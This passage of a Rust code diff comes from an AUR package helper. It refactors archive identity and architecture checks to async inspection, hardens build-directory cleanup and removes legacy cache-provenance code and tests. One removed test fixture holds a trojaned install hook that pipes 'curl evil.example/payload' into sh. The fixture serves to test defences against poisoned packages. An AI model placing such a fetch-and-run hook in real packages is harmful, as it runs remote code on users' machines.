-                "Rejecting cached build for {package_base}: incomplete outputs or archive identity/provenance mismatch"
-            );
-            return None;
-        }
-        Some(archives)
-    }
-
     fn archive_architecture_approved(
         srcinfo: &alpm_srcinfo::SourceInfoV1,
         output: &str,
@@ -3692,6 +3507,24 @@ impl AurClient {
         }
     }
 
+    async fn authorize_archives_async(
+        paths: &[PathBuf],
+        source: &ReviewedSource,
+        base: &str,
+        outputs: &[String],
+        fresh: bool,
+    ) -> Result<Vec<AuthorizedArchive>> {
+        let paths = paths.to_vec();
+        let source = source.clone();
+        let base = base.to_owned();
+        let outputs = outputs.to_vec();
+        tokio::task::spawn_blocking(move || {
+            Self::authorize_archives(&paths, &source, &base, &outputs, fresh)
+        })
+        .await
+        .context("AUR archive authorization task failed")?
+    }
+
     fn authorize_archives(
         paths: &[PathBuf],
         source: &ReviewedSource,
@@ -3711,7 +3544,7 @@ impl AurClient {
         // VCS recipes intentionally calculate pkgver during build. A changed
         // version still cannot change output names/base or approved root hooks.
         let dynamic_version = source.recomputes_version()? && fresh;
-        let architecture_metadata = alpm_srcinfo::SourceInfoV1::from_string(srcinfo);
+        let architecture_metadata = source.optional_srcinfo();
         paths
             .iter()
             .zip(outputs)
@@ -3720,37 +3553,37 @@ impl AurClient {
                 let inspection =
                     artifact_inspector::inspect_archive(&snapshot.path())?.into_inspection();
                 snapshot.verify_sha256(&inspection.archive_sha256)?;
-                let identity = Self::cached_archive_identity(Path::new(&snapshot.handoff()))?
-                    .context("Archive lacks package identity")?;
                 anyhow::ensure!(
-                    identity.name == *output
-                        && identity.base == base
-                        && (identity.version == expected_version || dynamic_version),
+                    inspection.package_name == *output
+                        && inspection.package_base == base
+                        && (inspection.package_version == expected_version || dynamic_version),
                     "AUR archive identity/version differs from reviewed source: {output}"
                 );
                 anyhow::ensure!(
-                    inspection.package_name == identity.name
-                        && inspection.package_base == identity.base
-                        && inspection.package_version == identity.version,
-                    "AUR inspection identity differs from package metadata: {output}"
-                );
-                let architecture = identity
-                    .architecture
-                    .as_deref()
-                    .context("Archive lacks architecture")?;
-                anyhow::ensure!(
-                    architecture_metadata.as_ref().is_ok_and(|metadata| {
-                        Self::archive_architecture_approved(metadata, output, architecture)
-                    }),
+                    architecture_metadata
+                        .as_ref()
+                        .ok()
+                        .and_then(Option::as_deref)
+                        .is_some_and(|metadata| {
+                            Self::archive_architecture_approved(
+                                metadata,
+                                output,
+                                &inspection.architecture,
+                            )
+                        }),
                     "AUR archive architecture is not approved for this host"
                 );
                 let declared = Self::srcinfo_install_script(srcinfo, output);
                 let expected_hook = declared
                     .as_deref()
-                    .map(|path| source.text(Path::new(path)))
+                    .map(|path| {
+                        source
+                            .text(Path::new(path))
+                            .map(|text| pkgbuild_digest(text.as_bytes()))
+                    })
                     .transpose()?;
                 anyhow::ensure!(
-                    identity.install_script.as_deref() == expected_hook,
+                    inspection.install_hook.as_deref() == expected_hook.as_deref(),
                     "AUR archive contains an undeclared or changed installation hook: {output}"
                 );
                 crate::core::security::audit::record_operation(
@@ -3871,7 +3704,7 @@ impl AurClient {
                 .all(|output| outputs.contains(output)),
             "Requested AUR outputs must belong to the authorized build output set"
         );
-        let primary = Self::authorize_archives(paths, source, base, outputs, fresh)?;
+        let primary = Self::authorize_archives_async(paths, source, base, outputs, fresh).await?;
         let primary_inspections: Vec<&artifact_inspector::ArtifactInspection> =
             primary.iter().map(|archive| &archive.inspection).collect();
         let profile = self.settings.aur.security_profile;
@@ -3918,8 +3751,8 @@ impl AurClient {
         // Restore the exact reviewed input snapshot before verification and the
         // secondary build so `pkgver()` mutations to `PKGBUILD` during the first
         // build do not cause the paired build to reject its own source tree.
-        source.restore_reviewed_files(pkg_dir)?;
-        source.verify(pkg_dir)?;
+        source.restore_reviewed_files_async(pkg_dir).await?;
+        source.verify_async(pkg_dir).await?;
         let mut secondary_env = self.makepkg_env(pkg_dir).await?;
         set_reproducible_source_epoch(&mut secondary_env, source)?;
         secondary_env.pgp_home = self
@@ -3935,7 +3768,8 @@ impl AurClient {
         let secondary_paths = Self::find_built_packages(pkg_dir, &secondary_env.pkgdest, outputs)
             .await
             .map_err(|_| AurError::PackageArchiveNotFound(base.to_owned()))?;
-        let secondary = Self::authorize_archives(&secondary_paths, source, base, outputs, fresh)?;
+        let secondary =
+            Self::authorize_archives_async(&secondary_paths, source, base, outputs, fresh).await?;
         let secondary_inspections: Vec<&artifact_inspector::ArtifactInspection> = secondary
             .iter()
             .map(|archive| &archive.inspection)
@@ -3965,190 +3799,6 @@ impl AurClient {
             profile,
             requested_outputs: requested_outputs.iter().cloned().collect(),
         })
-    }
-
-    /// Retained metadata/hook regression checks. These are necessary but
-    /// insufficient to establish provenance of the rest of an archive;
-    /// production therefore never reuses these legacy cached archives.
-    #[cfg(test)]
-    fn cached_artifact_provenance_ok(
-        archive: &Path,
-        pkg_dir: &Path,
-        package_base: &str,
-        output: &str,
-    ) -> bool {
-        let srcinfo = match std::fs::read_to_string(pkg_dir.join(".SRCINFO")) {
-            Ok(srcinfo) => srcinfo,
-            Err(error) => {
-                tracing::warn!(
-                    "Cached artifact provenance for {output}: unreadable .SRCINFO in {}: {error}; rejecting cache hit",
-                    pkg_dir.display()
-                );
-                return false;
-            }
-        };
-        let Some(expected_version) = srcinfo_version(&srcinfo) else {
-            tracing::warn!(
-                "Cached artifact provenance for {output}: .SRCINFO has no usable version; rejecting cache hit"
-            );
-            return false;
-        };
-        let Some(expected_base) = Self::srcinfo_pkgbase(&srcinfo) else {
-            tracing::warn!(
-                "Cached artifact provenance for {output}: .SRCINFO declares no pkgbase; rejecting cache hit"
-            );
-            return false;
-        };
-        if expected_base != package_base {
-            tracing::warn!(
-                "Cached artifact provenance for {output}: .SRCINFO pkgbase '{expected_base}' does not match package base '{package_base}'; rejecting cache hit"
-            );
-            return false;
-        }
-
-        let Some(identity) = (match Self::cached_archive_identity(archive) {
-            Ok(identity) => identity,
-            Err(error) => {
-                tracing::warn!(
-                    "Cached artifact provenance for {output}: cannot read metadata from {}: {error}; rejecting cache hit",
-                    archive.display()
-                );
-                return false;
-            }
-        }) else {
-            tracing::warn!(
-                "Cached artifact provenance for {output}: {} has no readable .PKGINFO; rejecting cache hit",
-                archive.display()
-            );
-            return false;
-        };
-
-        if identity.name != output
-            || identity.version != expected_version
-            || identity.base != package_base
-        {
-            tracing::warn!(
-                "Cached artifact provenance for {output}: {} claims '{}' '{}' in base '{}', expected '{}' in base '{package_base}' from .SRCINFO; rejecting cache hit",
-                archive.display(),
-                identity.name,
-                identity.version,
-                identity.base,
-                expected_version
-            );
-            return false;
-        }
-
-        let architecture_metadata = alpm_srcinfo::SourceInfoV1::from_string(&srcinfo);
-        if !identity
-            .architecture
-            .as_deref()
-            .is_some_and(|architecture| {
-                architecture_metadata.as_ref().is_ok_and(|metadata| {
-                    Self::archive_architecture_approved(metadata, output, architecture)
-                })
-            })
-        {
-            tracing::warn!(
-                "Cached artifact provenance for {output}: architecture missing or not approved for this host; rejecting cache hit"
-            );
-            return false;
-        }
-
-        match Self::srcinfo_install_script(&srcinfo, output) {
-            Some(install_file) => {
-                let Some(embedded) = identity.install_script.as_deref() else {
-                    tracing::warn!(
-                        "Cached artifact provenance for {output}: reviewed PKGBUILD declares install script '{install_file}' but {} embeds no .INSTALL; rejecting cache hit",
-                        archive.display()
-                    );
-                    return false;
-                };
-                let expected = match std::fs::read_to_string(pkg_dir.join(&install_file)) {
-                    Ok(expected) => expected,
-                    Err(error) => {
-                        tracing::warn!(
-                            "Cached artifact provenance for {output}: cannot read declared install script {install_file}: {error}; rejecting cache hit"
-                        );
-                        return false;
-                    }
-                };
-                if embedded != expected {
-                    tracing::warn!(
-                        "Cached artifact provenance for {output}: .INSTALL hook in {} does not match the reviewed install script '{install_file}'; rejecting cache hit",
-                        archive.display()
-                    );
-                    return false;
-                }
-            }
-            None if identity.install_script.is_some() => {
-                tracing::warn!(
-                    "Cached artifact provenance for {output}: reviewed PKGBUILD declares no install script but {} embeds a .INSTALL hook; rejecting cache hit",
-                    archive.display()
-                );
-                return false;
-            }
-            None => {}
-        }
-
-        true
-    }
-
-    /// Read `.PKGINFO` (and `.INSTALL` when present) from a package archive
-    /// in a single bounded pass. Returns `Ok(None)` when the archive carries
-    /// no `.PKGINFO` member at all.
-    fn cached_archive_identity(archive: &Path) -> Result<Option<CachedArchiveIdentity>> {
-        let reader = Self::package_archive_reader(archive, MAX_DECOMPRESSED_BYTES)?;
-        let mut tar_archive = tar::Archive::new(reader);
-        let mut pkginfo: Option<String> = None;
-        let mut install_script: Option<String> = None;
-        for entry in tar_archive.entries()? {
-            let entry = entry?;
-            let entry_path = entry.path()?.into_owned();
-            let normalized = crate::core::archive::stripped_archive_path(&entry_path, 0)?;
-            match normalized.as_deref().and_then(Path::to_str) {
-                Some(".PKGINFO") => {
-                    anyhow::ensure!(
-                        pkginfo.is_none() && entry.header().entry_type().is_file(),
-                        "Duplicate or non-regular .PKGINFO"
-                    );
-                    pkginfo = Some(Self::read_bounded_archive_member(entry)?);
-                }
-                Some(".INSTALL") => {
-                    anyhow::ensure!(
-                        install_script.is_none() && entry.header().entry_type().is_file(),
-                        "Duplicate or non-regular .INSTALL"
-                    );
-                    install_script = Some(Self::read_bounded_archive_member(entry)?);
-                }
-                _ => {}
-            }
-        }
-        let Some(pkginfo) = pkginfo else {
-            return Ok(None);
-        };
-        let architecture = pkginfo
-            .lines()
-            .filter_map(|line| {
-                line.split_once('=').and_then(|(key, value)| {
-                    (key.trim() == "arch").then(|| value.trim().to_owned())
-                })
-            })
-            .collect::<Vec<_>>();
-        anyhow::ensure!(
-            architecture.len() <= 1,
-            "Archive has duplicate architecture fields"
-        );
-        Ok(
-            Self::parse_pkginfo_identity(&pkginfo).map(|(name, version, base)| {
-                CachedArchiveIdentity {
-                    name,
-                    version,
-                    base,
-                    install_script,
-                    architecture: architecture.into_iter().next(),
-                }
-            }),
-        )
     }
 
     /// Read one archive member with the same size cap as `.PKGINFO` reads.
@@ -4199,14 +3849,6 @@ impl AurClient {
             }
         }
         Some((name?, version?, base))
-    }
-
-    /// Extract `(pkgname, full-version, pkgbase)` from `.PKGINFO` content.
-    /// `pkgbase` is mandatory for provenance: makepkg always emits it, so an
-    /// archive without one is not a makepkg product and must not be trusted.
-    fn parse_pkginfo_identity(content: &str) -> Option<(String, String, String)> {
-        let (name, version, base) = Self::parse_pkginfo_fields(content)?;
-        Some((name, version, base?))
     }
 
     /// Extract the `pkgbase` value from `.SRCINFO` text (first occurrence).
@@ -5158,7 +4800,7 @@ impl AurClient {
         }
 
         let source_dir = pkgbuild_path.parent().context("Missing source directory")?;
-        let source = ReviewedSource::capture(source_dir)?;
+        let source = ReviewedSource::capture_async(source_dir).await?;
         let pkgbuild_bytes = source
             .files
             .get(Path::new("PKGBUILD"))
@@ -5444,23 +5086,6 @@ impl AurClient {
         })
     }
 
-    #[cfg(test)]
-    fn cache_path(&self, package: &str) -> PathBuf {
-        self.build_dir
-            .join("_buildcache")
-            .join(format!("{package}.hash"))
-    }
-
-    /// Install the built package via direct ALPM or elevated OMG transaction.
-    #[cfg(test)]
-    pub(crate) async fn install_built_packages(
-        batches: &[BuiltPackages],
-        sudoloop: Option<&crate::core::sudoloop::SudoLoop>,
-    ) -> Result<()> {
-        Self::install_built_packages_with_attended(batches, sudoloop, console::user_attended())
-            .await
-    }
-
     pub(crate) async fn install_built_packages_with_attended(
         batches: &[BuiltPackages],
         sudoloop: Option<&crate::core::sudoloop::SudoLoop>,
@@ -5470,7 +5095,9 @@ impl AurClient {
             anyhow::bail!("AUR build produced no package archives to install");
         }
 
-        let settings = Settings::load()?;
+        let settings = tokio::task::spawn_blocking(Settings::load)
+            .await
+            .context("AUR settings load task failed")??;
         settings.aur.validate_security_profile()?;
         let profile = settings.aur.security_profile;
         let total_archives: usize = batches.iter().map(BuiltPackages::len).sum();
@@ -5533,7 +5160,9 @@ impl AurClient {
         if let Some(sl) = sudoloop {
             sl.refresh_now().await;
         }
-        let settings = Settings::load()?;
+        let settings = tokio::task::spawn_blocking(Settings::load)
+            .await
+            .context("AUR settings load task failed")??;
         settings.aur.validate_security_profile()?;
         let current_profile = settings.aur.security_profile;
         for batch in batches {
@@ -5552,30 +5181,52 @@ impl AurClient {
         // a build that may be awaiting user input or resolving dependencies.
         let _lifecycle_guard = BuildLifecycleLease::try_exclusive(self.open_lifecycle_lock()?)
             .context("Cannot clean AUR cache: a build or another cleanup may be active")?;
-        if self.build_dir.exists() {
-            if let Some(user) = original_user() {
-                let status = sudo_as_user_program(&user, "rm")?
-                    .args(["-rf", "--"])
-                    .arg(&self.build_dir)
-                    .status()?;
-                if !status.success() {
-                    anyhow::bail!("Failed to clean directory as user '{user}'");
+        match std::fs::symlink_metadata(&self.build_dir) {
+            Ok(meta) => {
+                anyhow::ensure!(
+                    meta.file_type().is_dir(),
+                    "Refusing to clean AUR build directory {}: path is not a real directory",
+                    self.build_dir.display()
+                );
+                if let Some(user) = original_user() {
+                    let status = sudo_as_user_program(&user, "rm")?
+                        .args(["-rf", "--"])
+                        .arg(&self.build_dir)
+                        .status()?;
+                    if !status.success() {
+                        anyhow::bail!("Failed to clean directory as user '{user}'");
+                    }
+                    let status = sudo_as_user_program(&user, "mkdir")?
+                        .args(["-p", "--"])
+                        .arg(&self.build_dir)
+                        .status()?;
+                    if !status.success() {
+                        anyhow::bail!("Failed to recreate directory as user '{user}'");
+                    }
+                } else {
+                    std::fs::remove_dir_all(&self.build_dir)?;
+                    std::fs::create_dir_all(&self.build_dir)?;
                 }
-                let status = sudo_as_user_program(&user, "mkdir")?
-                    .args(["-p", "--"])
-                    .arg(&self.build_dir)
-                    .status()?;
-                if !status.success() {
-                    anyhow::bail!("Failed to recreate directory as user '{user}'");
-                }
-            } else {
-                std::fs::remove_dir_all(&self.build_dir)?;
-                std::fs::create_dir_all(&self.build_dir)?;
+                println!(
+                    "{} Cleaned all AUR build directories",
+                    crate::cli::style::positive("✓")
+                );
             }
-            println!(
-                "{} Cleaned all AUR build directories",
-                crate::cli::style::positive("✓")
-            );
+            Err(error) if error.kind() == std::io::ErrorKind::NotFound => {}
+            Err(error) => {
+                return Err(error).with_context(|| {
+                    format!(
+                        "Failed to inspect AUR build directory {}",
+                        self.build_dir.display()
+                    )
+                });
+            }
+        }
+        if let Some(cache) = PAIRED_BUILD_CACHE.get() {
+            cache
+                .lock()
+                .map_err(|_| anyhow::anyhow!("AUR paired-build cache lock was poisoned"))?
+                .clear();
         }
         Ok(())
     }
@@ -5647,16 +5298,10 @@ async fn search_detailed_at(endpoint: &str, query: &str) -> Result<Vec<AurPackag
         urlencoding::encode(query)
     );
 
-    let response = shared_client()
-        .get(&url)
-        .send()
-        .await
-        .map_err(redact_aur_transport_error)?;
-    let response: AurDetailedResponse = decode_aur_rpc_response(response).await?;
+    let results: Vec<AurPackageDetail> = fetch_aur_rpc(&url).await?;
 
     // SECURITY: Validate all names in response
-    let mut results = response
-        .results
+    let mut results = results
         .into_iter()
         .filter(|p| {
             if let Err(e) = crate::core::security::validate_package_name(&p.name) {
@@ -5686,33 +5331,16 @@ pub(crate) async fn info_detailed_at(
         "{endpoint}?v=5&type=info&arg[]={}",
         urlencoding::encode(package)
     );
-    let response = shared_client()
-        .get(url)
-        .send()
-        .await
-        .map_err(redact_aur_transport_error)?;
-    let mut response: AurDetailedResponse = decode_aur_rpc_response(response).await?;
+    let mut results: Vec<AurPackageDetail> = fetch_aur_rpc(&url).await?;
     anyhow::ensure!(
-        response.results.iter().all(|row| row.name == package),
+        results.iter().all(|row| row.name == package),
         "AUR RPC info response contained an unrequested package"
     );
     anyhow::ensure!(
-        response.results.len() <= 1,
+        results.len() <= 1,
         "AUR RPC info response contained a duplicate package"
     );
-    Ok(response.results.pop())
-}
-
-#[derive(Debug)]
-struct AurDetailedResponse {
-    results: Vec<AurPackageDetail>,
-}
-
-impl AurRpcPayload for AurDetailedResponse {
-    type Results = Vec<AurPackageDetail>;
-    fn from_results(results: Self::Results) -> Self {
-        Self { results }
-    }
+    Ok(results.pop())
 }
 
 #[derive(Debug, Deserialize, Clone)]
@@ -5784,7 +5412,10 @@ mod tests {
         .unwrap()
     }
 
-    async fn s72_info_reply(rows: &[(&str, &str)], requested: &[&str]) -> Result<AurResponse> {
+    async fn s72_info_reply(
+        rows: &[(&str, &str)],
+        requested: &[&str],
+    ) -> Result<Vec<AurJsonPackage>> {
         let (endpoint, server) = rpc_body_server(s72_rpc_json(rows), false).await?;
         let names = requested
             .iter()
@@ -5868,16 +5499,12 @@ mod tests {
         let response =
             s72_info_reply(&[("other-demo", "2.0-1"), ("aur-demo", "2.0-1")], requested).await?;
         let identities: Vec<_> = response
-            .results
             .iter()
             .map(|package| (package.name.as_str(), package.version.as_str()))
             .collect();
         assert_eq!(identities, [("other-demo", "2.0-1"), ("aur-demo", "2.0-1")]);
         let empty = s72_info_reply(&[], requested).await?;
-        assert!(
-            empty.results.is_empty(),
-            "deleted AUR packages may be absent"
-        );
+        assert!(empty.is_empty(), "deleted AUR packages may be absent");
         Ok(())
     }
 
@@ -6560,7 +6187,7 @@ mod tests {
                 .get(endpoint)
                 .send()
                 .await?;
-            let error = decode_aur_rpc_response::<AurResponse>(response)
+            let error = decode_aur_rpc_response::<Vec<AurJsonPackage>>(response)
                 .await
                 .expect_err("oversized valid JSON must be rejected");
             assert!(error.to_string().contains("16 MiB"), "{error:#}");
@@ -6594,7 +6221,7 @@ mod tests {
             .send()
             .await?;
         assert_eq!(response.content_length(), None);
-        let error = decode_aur_rpc_response::<AurResponse>(response)
+        let error = decode_aur_rpc_response::<Vec<AurJsonPackage>>(response)
             .await
             .expect_err("streamed oversized JSON must be rejected without Content-Length");
         assert!(error.to_string().contains("16 MiB"), "{error:#}");
@@ -6612,9 +6239,8 @@ mod tests {
             .send()
             .await?;
         assert!(
-            decode_aur_rpc_response::<AurResponse>(response)
+            decode_aur_rpc_response::<Vec<AurJsonPackage>>(response)
                 .await?
-                .results
                 .is_empty()
         );
         server.await??;
@@ -6634,7 +6260,7 @@ mod tests {
             .get(endpoint)
             .send()
             .await?;
-        let error = decode_aur_rpc_response::<AurResponse>(response)
+        let error = decode_aur_rpc_response::<Vec<AurJsonPackage>>(response)
             .await
             .unwrap_err();
         assert_eq!(
@@ -6667,7 +6293,7 @@ mod tests {
             .get(endpoint)
             .send()
             .await?;
-        let error = decode_aur_rpc_response::<AurResponse>(response)
+        let error = decode_aur_rpc_response::<Vec<AurJsonPackage>>(response)
             .await
             .unwrap_err();
         assert_eq!(
@@ -6767,7 +6393,7 @@ mod tests {
         });
 
         let response = AurClient::rpc_info_chunk_at(&endpoint, &["example".to_string()]).await?;
-        assert!(response.results.is_empty());
+        assert!(response.is_empty());
         server.await??;
         Ok(())
     }
@@ -6788,9 +6414,9 @@ mod tests {
         std::fs::write(directory.path().join("optional-helper"), "evil\n")?;
         assert!(source.verify(directory.path()).is_err());
         let valid = "pkgname = example\npkgver = 1-1\npkgbase = example\n";
-        assert!(AurClient::parse_pkginfo_identity(valid).is_some());
+        assert!(AurClient::parse_pkginfo_fields(valid).is_some());
         for extra in ["pkgname = other\n", "pkgver = 2-1\n", "pkgbase = other\n"] {
-            assert!(AurClient::parse_pkginfo_identity(&format!("{valid}{extra}")).is_none());
+            assert!(AurClient::parse_pkginfo_fields(&format!("{valid}{extra}")).is_none());
         }
         Ok(())
     }
@@ -6843,17 +6469,6 @@ mod tests {
         let source = ReviewedSource::capture(directory.path())?;
         source.verify(directory.path())?;
         assert!(source.files.contains_key(Path::new("LICENSES/0BSD.txt")));
-        Ok(())
-    }
-
-    #[test]
-    fn live_antigravity_checkout_is_reviewable_when_present() -> Result<()> {
-        let path = PathBuf::from(std::env::var("HOME").unwrap_or_default())
-            .join(".cache/omg/aur/antigravity");
-        if !path.join("PKGBUILD").is_file() {
-            return Ok(());
-        }
-        ReviewedSource::capture(&path).with_context(|| format!("capture {}", path.display()))?;
         Ok(())
     }
 
@@ -6972,11 +6587,12 @@ mod tests {
             .is_err()
         );
         // The previously approved snapshot still carries the original bytes.
-        let identity =
-            AurClient::cached_archive_identity(Path::new(&accepted[0].handoff()))?.unwrap();
+        accepted[0]
+            .snapshot
+            .verify_sha256(&accepted[0].inspection.archive_sha256)?;
         assert_eq!(
-            identity.install_script.as_deref(),
-            Some("post_install() { :; }\n")
+            accepted[0].inspection.install_hook.as_deref(),
+            Some(pkgbuild_digest(b"post_install() { :; }\n").as_str())
         );
         std::fs::write(directory.path().join("demo.install"), "changed")?;
         assert!(source.verify(directory.path()).is_err());
@@ -7062,7 +6678,7 @@ mod tests {
 
     #[test]
     fn aur_rpc_error_envelope_is_not_an_empty_success() {
-        let error = decode_aur_rpc_body::<AurResponse>(
+        let error = decode_aur_rpc_body::<Vec<AurJsonPackage>>(
             br#"{"type":"error","error":"Incorrect request type specified.","results":"malformed"}"#,
         )
         .expect_err("AUR RPC error envelopes must fail");
@@ -7076,16 +6692,16 @@ mod tests {
 
     #[test]
     fn aur_rpc_success_envelope_still_decodes() {
-        let response = decode_aur_rpc_body::<AurResponse>(
+        let results = decode_aur_rpc_body::<Vec<AurJsonPackage>>(
             br#"{"type":"search","resultcount":0,"results":[]}"#,
         )
         .expect("valid AUR RPC response");
 
-        assert!(response.results.is_empty());
-        let response = decode_aur_rpc_body::<AurResponse>(&s72_rpc_json(&[("aur-demo", "2.0-1")]))
-            .expect("valid nonempty AUR RPC response");
-        let identities: Vec<_> = response
-            .results
+        assert!(results.is_empty());
+        let results =
+            decode_aur_rpc_body::<Vec<AurJsonPackage>>(&s72_rpc_json(&[("aur-demo", "2.0-1")]))
+                .expect("valid nonempty AUR RPC response");
+        let identities: Vec<_> = results
             .iter()
             .map(|package| (package.name.as_str(), package.version.as_str()))
             .collect();
@@ -7273,33 +6889,6 @@ mod tests {
 
         assert_eq!(
             AurClient::find_package_in_dir(directory.path(), "requested"),
-            None
-        );
-    }
-
-    #[test]
-    fn build_only_rejects_cached_archives_with_mismatched_identity() {
-        let directory = tempfile::tempdir().unwrap();
-        let pkg_dir = directory.path().join("pkg");
-        std::fs::create_dir(&pkg_dir).unwrap();
-        std::fs::write(
-            pkg_dir.join(".SRCINFO"),
-            "pkgbase = requested\npkgver = 1.0\npkgrel = 1\n\npkgname = requested\n",
-        )
-        .unwrap();
-        let archive = directory.path().join("requested.pkg.tar.gz");
-        write_tar_gz(
-            &archive,
-            &[(".PKGINFO", b"pkgname = different\npkgver = 1.0-1\n")],
-        );
-
-        assert_eq!(
-            AurClient::select_cached_artifacts(
-                vec![archive],
-                &["requested".to_string()],
-                &pkg_dir,
-                "requested"
-            ),
             None
         );
     }
@@ -7948,6 +7537,7 @@ mod tests {
                 PathBuf::from(".SRCINFO"),
                 format!("install = {hook}\n").into_bytes(),
             )]),
+            modes: std::collections::BTreeMap::new(),
             symlinks: std::collections::BTreeSet::new(),
             digest: "a".repeat(64),
             parsed_srcinfo: OnceLock::new(),
@@ -7969,18 +7559,6 @@ mod tests {
         assert!(!error.contains(['\n', '\r', '\u{1b}', '\u{202e}']));
         assert!(error.contains("file\\n\\u{1b}[2J"));
         Ok(())
-    }
-
-    #[test]
-    fn pkgbuild_review_summary_is_one_line_without_source_text() {
-        let digest = pkgbuild_digest(b"pkgname=demo\nsource=('https://example.test')\n");
-        let summary = pkgbuild_review_summary("demo", &digest, 2);
-        assert!(summary.contains("AUR"));
-        assert!(summary.contains("demo"));
-        assert!(summary.contains("2 files"));
-        assert!(summary.contains(&digest[..12]));
-        assert!(!summary.contains("source="));
-        assert!(!summary.contains('\n'));
     }
 
     #[test]
@@ -8133,6 +7711,7 @@ mod tests {
         );
         let source = ReviewedSource {
             files,
+            modes: std::collections::BTreeMap::new(),
             symlinks: std::collections::BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -8634,21 +8213,6 @@ mod tests {
     }
 
     #[test]
-    fn reviewed_pkgbuild_digest_rejects_changed_bytes() {
-        let directory = tempfile::tempdir().expect("temporary build directory");
-        let path = directory.path().join("PKGBUILD");
-        let reviewed = b"pkgname=example\npkgver=1\n";
-        std::fs::write(&path, reviewed).expect("write reviewed PKGBUILD");
-        let digest = pkgbuild_digest(reviewed);
-
-        verify_reviewed_pkgbuild(&path, &digest).expect("unchanged PKGBUILD must match");
-        std::fs::write(&path, b"pkgname=other\npkgver=1\n").expect("replace PKGBUILD");
-        let error = verify_reviewed_pkgbuild(&path, &digest)
-            .expect_err("changed PKGBUILD must fail its review seal");
-        assert!(error.to_string().contains("changed after review"));
-    }
-
-    #[test]
     fn no_makepkg_invocation_can_install_dependencies() {
         let client = AurClient::new().expect("test settings must load");
         for args in [client.makepkg_args(), client.makepkg_args_sandbox()] {
@@ -8670,6 +8234,7 @@ mod tests {
         };
         let source = ReviewedSource {
             files: std::collections::BTreeMap::new(),
+            modes: std::collections::BTreeMap::new(),
             symlinks: std::collections::BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -8685,6 +8250,7 @@ mod tests {
     fn reviewed_source_optional_metadata_preserves_absence_and_parse_errors() -> Result<()> {
         let mut source = ReviewedSource {
             files: std::collections::BTreeMap::new(),
+            modes: std::collections::BTreeMap::new(),
             symlinks: std::collections::BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -9006,7 +8572,9 @@ mod tests {
 
     #[test]
     fn rollback_errors_do_not_contain_literal_escape_text() {
-        let not_found = historical_version_not_found_message("example", "1.0-1");
+        let not_found = crate::package_managers::aur::history::historical_version_not_found_message(
+            "example", "1.0-1",
+        );
         assert!(!not_found.contains('\\'));
 
         let build_failed = AurClient::historical_build_failure_message(
@@ -9437,6 +9005,7 @@ mod tests {
                 PathBuf::from(".SRCINFO"),
                 b"install = demo.install\n".to_vec(),
             )]),
+            modes: std::collections::BTreeMap::new(),
             symlinks: std::collections::BTreeSet::new(),
             digest: String::new(),
             parsed_srcinfo: OnceLock::new(),
@@ -9647,29 +9216,6 @@ mod tests {
         write_tar_gz(path, &entries);
     }
 
-    /// A reviewed checkout: `.SRCINFO` matching the PKGBUILD plus the
-    /// install script it declares.
-    fn provenance_pkg_dir(
-        dir: &Path,
-        srcinfo: &str,
-        install_file: Option<(&str, &str)>,
-    ) -> PathBuf {
-        let pkg_dir = dir.join("mypkg");
-        std::fs::create_dir(&pkg_dir).expect("pkg dir");
-        let (base, rest) = srcinfo
-            .split_once('\n')
-            .expect("fixture starts with pkgbase");
-        let srcinfo = format!("{base}\narch = any\n{rest}");
-        std::fs::write(pkg_dir.join(".SRCINFO"), srcinfo).expect("srcinfo");
-        if let Some((name, content)) = install_file {
-            std::fs::write(pkg_dir.join(name), content).expect("install script");
-        }
-        pkg_dir
-    }
-
-    const LEGIT_INSTALL: &str = "pre_install() {\n  echo legit\n}\n";
-    const TROJAN_INSTALL: &str = "pre_install() {\n  curl evil.example/payload | sh\n}\n";
-
     // Fixture-only code. The real archive reader and sealed output authorization
     // must enforce each requested output's declared architecture independently.
     fn assert_split_architecture_authorization(
@@ -9724,14 +9270,11 @@ mod tests {
             if accepted {
                 let authorized = authorized?;
                 assert_eq!(authorized.len(), requested.len());
-                for (snapshot, (name, architecture)) in authorized.iter().zip(requested) {
-                    let identity =
-                        AurClient::cached_archive_identity(Path::new(&snapshot.handoff()))?
-                            .expect("sealed accepted archive must retain its actual metadata");
-                    assert_eq!(identity.name, *name);
-                    assert_eq!(identity.base, "split");
-                    assert_eq!(identity.version, "1.0-1");
-                    assert_eq!(identity.architecture.as_deref(), Some(*architecture));
+                for (archive, (name, architecture)) in authorized.iter().zip(requested) {
+                    assert_eq!(archive.inspection.package_name, *name);
+                    assert_eq!(archive.inspection.package_base, "split");
+                    assert_eq!(archive.inspection.package_version, "1.0-1");
+                    assert_eq!(archive.inspection.architecture, *architecture);
                 }
             } else {
                 let error =
@@ -9740,18 +9283,6 @@ mod tests {
                     error.to_string(),
                     "AUR archive architecture is not approved for this host"
                 );
-            }
-            // Retained legacy metadata check is cfg(test), not production reuse.
-            let cached = AurClient::select_cached_artifacts(
-                paths.clone(),
-                &outputs,
-                source_dir.path(),
-                "split",
-            );
-            if accepted {
-                assert_eq!(cached, Some(paths.clone()));
-            } else {
-                assert_eq!(cached, None);
             }
             assert_eq!(std::fs::read(source_dir.path().join("PKGBUILD"))?, pkgbuild);
             assert_eq!(
@@ -9887,13 +9418,6 @@ mod tests {
                 ],
             );
             let outputs = ["fixture".to_string()];
-            let cached = AurClient::select_cached_artifacts(
-                vec![archive.clone()],
-                &outputs,
-                &pkg_dir,
-                "fixture",
-            )
-            .is_some();
             let reviewed = ReviewedSource::capture(&pkg_dir)?;
             let authorized = AurClient::authorize_archives(
                 std::slice::from_ref(&archive),
@@ -9907,252 +9431,16 @@ mod tests {
                 expected,
                 "final check: {declared:?} / {actual:?}: {authorized:?}"
             );
-            assert_eq!(
-                cached, expected,
-                "cache eligibility: {declared:?} / {actual:?}"
-            );
         }
         Ok(())
-    }
-
-    #[test]
-    fn select_cached_artifact_rejects_mismatched_install_hook() {
-        // SEC-R2-01: a poisoned cache with a matching pkgname but a trojaned
-        // .INSTALL hook must NEVER be installed from cache; it must fall
-        // through to a fresh, reviewed rebuild.
-        let dir = tempfile::tempdir().expect("temp dir");
-        let pkg_dir = provenance_pkg_dir(
-            dir.path(),
-            "pkgbase = mypkg\npkgver = 1.0\npkgrel = 1\n\npkgname = mypkg\ninstall = mypkg.install\n",
-            Some(("mypkg.install", LEGIT_INSTALL)),
-        );
-        let poisoned = dir.path().join("mypkg-1.0-1-x86_64.pkg.tar.gz");
-        write_pkg_archive(
-            &poisoned,
